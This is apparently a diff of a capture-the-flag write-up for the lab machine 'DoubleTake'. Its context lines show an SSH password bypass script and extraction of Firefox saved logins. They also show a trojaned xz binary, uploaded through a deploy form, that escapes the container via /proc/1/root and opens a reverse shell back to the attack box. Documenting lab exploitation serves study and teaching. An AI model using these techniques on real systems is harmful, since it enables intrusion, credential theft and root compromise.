@@ -22,11 +22,11 @@ DoubleTake exposes only two services: OpenSSH on 22 and nginx on 80. The SSH ban
 
 The target offers no credentials and no obvious third service, so I kept the opening scan short and version-focused.
 
-```
+```bash
 nmap -Pn -p22,80 -sV 10.129.83.223
 ```
 
-```
+```text
 Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-27 02:07 +0000
 Nmap scan report for 10.129.83.223
 Host is up (0.079s latency).
@@ -54,7 +54,7 @@ The mechanism starts with a return value. In musl, `crypt()` returns `"*"` when 
 
 Delivery is the other half, and it starts with a wrong password. The first password attempt is deliberately wrong. That failed exchange primes the connection and gets the stored hash's salt into play, and OpenSSH keeps the TCP session open for another try. On the second askpass call in that same session, the helper sends 300 `A` characters. musl returns `"*"`, OpenSSH compares it with the locked `"*"` and accepts. The first attempt fails and the second succeeds on the same TCP connection; the state file in the helper is what changes its answer between calls.
 
-```
+```bash
 cat > /tmp/sshole.sh <<'EOF'
 #!/bin/sh
 host="${1:?host}"; port="${2:-22}"; user="${3:?user}"
@@ -79,7 +79,7 @@ chmod +x /tmp/sshole.sh
 /tmp/sshole.sh 10.129.83.223 22 alpine
 ```
 
-```
+```text
 uid=1000(alpine) gid=1000(alpine) groups=1000(alpine)
 alpine
 7f906e0ee8ec
@@ -102,15 +102,15 @@ The `id` and `/etc/os-release` lines confirm an Alpine userland while the kernel
 
 The alpine home directory contains a `.mozilla` tree. Listing `~/.mozilla/firefox` exposes `profiles.ini` and one profile directory, `zentara.default`. The ini file confirms the name and marks it default.
 
-```
+```bash
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls ~/.mozilla/firefox'
 ```
 
-```
+```bash
 /tmp/sshole.sh 10.129.83.223 22 alpine 'cat ~/.mozilla/firefox/profiles.ini; cat ~/.mozilla/firefox/zentara.default/logins.json'
 ```
 
-```
+```text
 [Profile0]
 Name=default
 IsRelative=1
@@ -125,12 +125,12 @@ StartWithLastProfile=1
 
 The saved login names `http://172.17.0.1` and realm `Zentara`. Its `encType` is `0`, which means the username and password are plain base64 fields with no Firefox master password in the way.
 
-```
+```bash
 echo Ym9i | base64 -d; echo
 echo Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ== | base64 -d; echo
 ```
 
-```
+```text
 bob
 CorrectHorseBatteryStaple
 ```
@@ -141,11 +141,11 @@ CorrectHorseBatteryStaple
 
 With `encType` set to `0` and no master password, the saved profile hands over both fields as cleartext. The pair is `bob:CorrectHorseBatteryStaple`. I tried it over normal SSH before touching the web form.
 
-```
+```bash
 sshpass -p 'CorrectHorseBatteryStaple' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null bob@10.129.83.223 'cat ~/user.txt'
 ```
 
-```
+```text
 <USER_FLAG_REDACTED>
 ```
 
@@ -157,11 +157,11 @@ The login works directly, with no askpass helper and no 300-byte password. That 
 
 With the user flag captured, the same pair is worth trying on the other open port.
 
-```
+```bash
 curl -s -o /dev/null -w '%{http_code}\n' -u 'bob:CorrectHorseBatteryStaple' http://10.129.83.223/
 ```
 
-```
+```text
 200
 ```
 
@@ -171,11 +171,11 @@ The Zentara realm accepts the same username and password and returns `200`, so t
 
 `bob:CorrectHorseBatteryStaple` is the same pair that just opened SSH, and it is also the Basic auth credential for Zentara. With port 80 unlocked, I read the status and deploy pages before poking at forms.
 
-```
+```bash
 curl -s -u 'bob:CorrectHorseBatteryStaple' http://10.129.83.223/status | grep -E 'Engine|Docker 29.5.0|API Version|1.54'
 ```
 
-```
+```html
 <div class="label">Engine</div>
 <div class="value">Docker 29.5.0</div>
 <div class="label">API Version</div>
@@ -190,11 +190,11 @@ The status page gives away the daemon version, and the number matters. Docker 29
 
 The deploy page confirms the path in. It accepts a multipart upload with an `archive` file and a `workspace` path.
 
-```
+```bash
 curl -s -u 'bob:CorrectHorseBatteryStaple' http://10.129.83.223/deploy | grep -E 'enctype|name="(archive|workspace)"|xz-compressed'
 ```
 
-```
+```html
 <form id="deploy-form" enctype="multipart/form-data" class="page-form">
 <input type="file" name="archive" id="archive" accept=".tar,.tar.gz,.tgz,.tar.xz,.txz">
 <input type="text" name="workspace" id="workspace" value="/workspace" placeholder="/workspace">
@@ -205,11 +205,11 @@ The file input lists `.tar`, `.tar.gz`, and `.tar.xz`, and the note gives xz the
 
 The container's own helper list is short. I checked it from the alpine shell instead of assuming the container ships the full host toolchain.
 
-```
+```bash
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls -la /usr/bin/xz /usr/bin/gzip /usr/bin/bzip2; which xz gzip bzip2'
 ```
 
-```
+```text
 ls: /usr/bin/gzip: No such file or directory
 lrwxrwxrwx    1 root     root            12 Nov  5 09:19 /usr/bin/bzip2 -> /bin/busybox
 -rwxr-xr-x    1 root     root         96680 Sep  9 21:27 /usr/bin/xz
@@ -230,7 +230,7 @@ Why xz, then? The deploy form and `/files` both accept `.tar.xz`, the deploy not
 
 The payload has to do two things at once: break out of the extraction namespace and keep a shell alive. A process started as a decompression helper is already root in the host's credential sense, but it is still inside the container's mount namespace. Mounting proc gives it a usable `/proc`, and `/proc/1/root` points at the host's root directory. `chroot` moves into that root, and bash does the rest.
 
-```
+```bash
 cat > /tmp/xz_trojan.c <<'EOF'
 #include <stdio.h>
 #include <stdlib.h>
@@ -252,14 +252,14 @@ The mount and chroot are the escape. The reverse shell command targets `10.10.17
 
 The container userland is musl, so I compiled statically; a dynamic glibc binary would not find its loader here. The archive keeps the path relative.
 
-```
+```bash
 mkdir -p /tmp/pkg/usr/bin
 gcc -static -o /tmp/pkg/usr/bin/xz /tmp/xz_trojan.c
 tar -C /tmp/pkg -cf /tmp/revshell.tar usr/bin/xz
 tar -tf /tmp/revshell.tar
 ```
 
-```
+```text
 usr/bin/xz
 ```
 
@@ -269,24 +269,24 @@ usr/bin/xz
 
 The archive entry is relative, so the `workspace` field decides where it lands. The default `/workspace` would bury it at `/workspace/usr/bin/xz`; `workspace=/` extracts the entry to `/usr/bin/xz` in the container. That is the flag that makes the overwrite useful.
 
-```
+```bash
 curl -s -u 'bob:CorrectHorseBatteryStaple' \
   -F 'archive=@/tmp/revshell.tar' \
   -F 'workspace=/' \
   http://10.129.83.223/deploy
 ```
 
-```
+```json
 {"deployment":{"created_at":1798388364,"filename":"revshell.tar","id":"dep-f7ab4c","size":768000,"status":"success","workspace":"/"},"status":"success"}
 ```
 
 The deployment responds with success and `workspace: "/"`. A quick look through the alpine shell confirms the extracted file is an ELF now.
 
-```
+```bash
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls -la /usr/bin/xz; file /usr/bin/xz'
 ```
 
-```
+```text
 -rwxrwxr-x    1 alpine   alpine      764336 Dec 27 02:08 /usr/bin/xz
 /usr/bin/xz: ELF 64-bit LSB executable, x86-64, version 1 (GNU/Linux), statically linked, BuildID[sha1]=aa1ac1cb3605f647a19da3f08cd354c1f4e4a60a, for GNU/Linux 3.2.0, not stripped
 ```
@@ -297,7 +297,7 @@ The deployment responds with success and `workspace: "/"`. A quick look through 
 
 The overwrite is in place. I built a harmless archive and sent one more compressed upload; this time the `xz` the daemon resolves is the trojan.
 
-```
+```bash
 mkdir -p /tmp/trig
 echo hello > /tmp/trig/test.txt
 tar -C /tmp/trig -cf - test.txt | xz > /tmp/trigger.tar.xz
@@ -307,7 +307,7 @@ curl -s -u 'bob:CorrectHorseBatteryStaple' \
   http://10.129.83.223/deploy
 ```
 
-```
+```json
 {"deployment":{"created_at":1798388382,"filename":"trigger.tar.xz","id":"dep-d999ab","size":192,"status":"success","workspace":"/workspace"},"status":"success"}
 ```
 
@@ -317,26 +317,26 @@ The trigger request succeeds, and the daemon has invoked the container's xz as h
 
 The archive overwrite is armed. The first trigger in the previous section only proved the request path; its callback had no listener to land in. I opened a listener on the attack box and sent the same harmless archive again. Any `.tar.xz` works here; the point is that the daemon has to invoke `xz` to decompress it, and that name now points at the trojan.
 
-```
+```bash
 nc -lvnp 4444
 ```
 
 With the listener running, I fired the upload from a second terminal.
 
-```
+```bash
 curl -s -u 'bob:CorrectHorseBatteryStaple' \
   -F 'archive=@/tmp/trigger.tar.xz' \
   -F 'workspace=/workspace' \
   http://10.129.83.223/deploy
 ```
 
-```
+```json
 {"deployment":{"created_at":1798388382,"filename":"trigger.tar.xz","id":"dep-d999ab","size":192,"status":"success","workspace":"/workspace"},"status":"success"}
 ```
 
 The deployment reports success while the listener catches the connection. The trojan has mounted proc, chrooted into `/proc/1/root`, and launched a host bash as root.
 
-```
+```text
 connect to [10.10.17.155] from (UNKNOWN) [10.129.83.223] 49292
 bash: cannot set terminal process group (1366): Inappropriate ioctl for device
 bash: no job control in this shell
@@ -356,7 +356,7 @@ root@doubletake:/# cat /root/root.txt
 
 If outbound TCP were blocked, the same helper could exfiltrate without a shell. A variant xz binary writes `id` output and the contents of `/root/root.txt` to `/workspace/host_exfil.txt`, which can then be read through the bob SSH account. The read side is plain and boring:
 
-```
+```bash
 sshpass -p 'CorrectHorseBatteryStaple' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null bob@10.129.83.223 'cat /workspace/host_exfil.txt'
 ```
 
